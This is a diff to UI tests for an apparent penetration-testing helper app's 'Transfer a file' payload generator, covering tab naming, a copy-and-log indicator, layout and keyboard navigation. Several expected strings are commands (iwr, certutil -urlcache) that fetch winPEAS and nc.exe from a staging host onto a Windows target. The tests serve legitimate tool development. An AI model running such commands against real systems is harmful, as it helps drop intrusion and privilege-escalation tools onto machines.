@@ -115,7 +115,7 @@ describe("Transfer a file", () => {
     expect(await pre(g, "iwr -Uri http://192.0.2.9/winPEASx64_ofs.exe -OutFile C:\\Users\\Public\\winPEASx64_ofs.exe -UseBasicParsing")).toBeInTheDocument();
     expect(localStorage.getItem("raven.transfer.dir.windows")).toBe("C:\\Users\\Public");
     // Another method is another tab; the serve command stays.
-    await user.click(g.getByRole("tab", { name: "certutil" }));
+    await user.click(g.getByRole("tab", { name: "HTTP certutil" }));
     expect(await pre(g, "certutil -urlcache -split -f http://192.0.2.9/winPEASx64_ofs.exe C:\\Users\\Public\\winPEASx64_ofs.exe")).toBeInTheDocument();
     expect(g.getByText(commandText("cd ~/tools/windows && python3 -m http.server 80"))).toBeInTheDocument();
   });
@@ -151,12 +151,12 @@ describe("Transfer a file", () => {
     const user = userEvent.setup();
     const { unmount } = mount("/payloads?generator=transfer", EXAM);
     const g = within(await generator());
-    expect(await g.findByRole("tab", { name: "bitsadmin" })).toBeInTheDocument();
-    expect(g.queryByRole("tab", { name: "certutil" })).not.toBeInTheDocument();
+    expect(await g.findByRole("tab", { name: "HTTP bitsadmin" })).toBeInTheDocument();
+    expect(g.queryByRole("tab", { name: "HTTP certutil" })).not.toBeInTheDocument();
     unmount();
     // In a lab the same method is offered.
     mount("/payloads?generator=transfer");
-    expect(await within(await generator()).findByRole("tab", { name: "certutil" })).toBeInTheDocument();
+    expect(await within(await generator()).findByRole("tab", { name: "HTTP certutil" })).toBeInTheDocument();
     void user;
   });
 
@@ -171,6 +171,24 @@ describe("Transfer a file", () => {
       hostIds: ["ms02"],
       content: { kind: "command", blocks: [{ command: "iwr -Uri http://192.0.2.9/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe -UseBasicParsing" }] },
     });
+  });
+
+  it("\"Copied and logged\" shows on the logged fetch only: another method was never copied", async () => {
+    // The log's checklist sync succeeds, so the copy and log reads as done.
+    m.checklistApplyEntryTicks.mockResolvedValue([]);
+    m.checklistApplyFacts.mockResolvedValue([]);
+    m.checklistApplyCover.mockResolvedValue([]);
+    const user = userEvent.setup();
+    mount("/payloads?generator=transfer");
+    const g = within(await generator());
+    await user.type(await g.findByRole("combobox", { name: "Value for FILE" }), "nc.exe");
+    await user.keyboard("{Meta>}{Enter}{/Meta}");
+    expect(await g.findByText("Copied and logged")).toBeInTheDocument();
+    await user.click(g.getByRole("tab", { name: "HTTP certutil" }));
+    expect(g.queryByText("Copied and logged")).not.toBeInTheDocument();
+    // Back on the method that was logged, with the same file, it says so again.
+    await user.click(within(g.getByRole("tablist", { name: "Methods" })).getAllByRole("tab")[0]!);
+    expect(g.getByText("Copied and logged")).toBeInTheDocument();
   });
 
   it("the palette opens the generator in the Payloads drawer", async () => {
@@ -226,6 +244,8 @@ describe("Transfer a file in Payloads: context and copy guard", () => {
     act(() => usePayloadsStore.getState().show("transfer"));
     const d = within(await screen.findByRole("complementary", { name: "Payloads" }));
     const g = within(await d.findByRole("region", { name: "Transfer a file" }));
+    // The drawer's Transfer tab names it; the generator draws no "Transfer a file" title (design spec §5.5).
+    expect(g.queryByRole("heading", { name: "Transfer a file" })).not.toBeInTheDocument();
     await user.type(await g.findByRole("combobox", { name: "Value for FILE" }), "nc.exe");
     await navigator.clipboard.writeText("untouched");
     await user.keyboard("{Meta>}{Enter}{/Meta}");
@@ -305,16 +325,23 @@ describe("Transfer a file: layout", () => {
     expect((await g.findByText(/copies the .* half/)).textContent).toMatch(/copies the MS02 half/);
   });
 
-  it("method pills are grouped under HTTP and Other with about 6 per group (the Windows HTTP group has 7)", async () => {
+  it("the methods are one list under \"Methods for Windows\": an HTTP group, then Other, each row with its why", async () => {
     mount("/payloads?generator=transfer");
     const g = within(await methodsRegion());
     await g.findAllByRole("tab");
-    const groups = g.getAllByRole("tablist");
-    expect(groups.map((x) => x.getAttribute("aria-label"))).toEqual(["HTTP methods", "Other methods"]);
-    for (const grp of groups) expect(within(grp).getAllByRole("tab").length).toBeLessThanOrEqual(7);
-    expect(within(groups[0]!).getByRole("tab", { name: "certutil" })).toBeInTheDocument();
-    expect(g.getByText("HTTP")).toBeInTheDocument();
-    expect(g.getByText("Other")).toBeInTheDocument();
+    expect(g.getByText("Methods for Windows")).toBeInTheDocument();
+    const list = g.getByRole("tablist", { name: "Methods" });
+    expect(g.getAllByRole("tablist")).toHaveLength(1);
+    const labels = [...list.querySelectorAll(".section-label, [role='tab']")].map((el) => (el.getAttribute("role") === "tab" ? "tab" : el.textContent));
+    expect(labels[0]).toBe("HTTP");
+    expect(labels.indexOf("Other")).toBeGreaterThan(1);
+    expect(labels.slice(1, labels.indexOf("Other")).every((l) => l === "tab")).toBe(true);
+    expect(list).toHaveAttribute("aria-orientation", "vertical");
+    // Each tab is named by its group and its method.
+    const certutil = within(list).getByRole("tab", { name: "HTTP certutil" });
+    expect(within(list).getAllByRole("tab", { name: /^Other / }).length).toBeGreaterThan(0);
+    // The fetch command's why, at the right of the row, describes the tab.
+    expect(certutil).toHaveAccessibleDescription(/\S/);
   });
 });
 
@@ -340,5 +367,17 @@ describe("Transfer a file: keyboard", () => {
     expect(tabs.at(-1)).toHaveFocus();
     await user.keyboard("{Home}");
     expect(tabs[0]).toHaveFocus();
+  });
+
+  it("↓ and ↑ move through the methods too, as the fit list beside them does", async () => {
+    const user = userEvent.setup();
+    mount("/payloads?generator=transfer");
+    const tabs = within(await methodsRegion()).getAllByRole("tab");
+    tabs[0]!.focus();
+    await user.keyboard("{ArrowDown}");
+    expect(tabs[1]).toHaveFocus();
+    expect(tabs[1]).toHaveAttribute("aria-selected", "true");
+    await user.keyboard("{ArrowUp}{ArrowUp}");
+    expect(tabs.at(-1)).toHaveFocus();
   });
 });
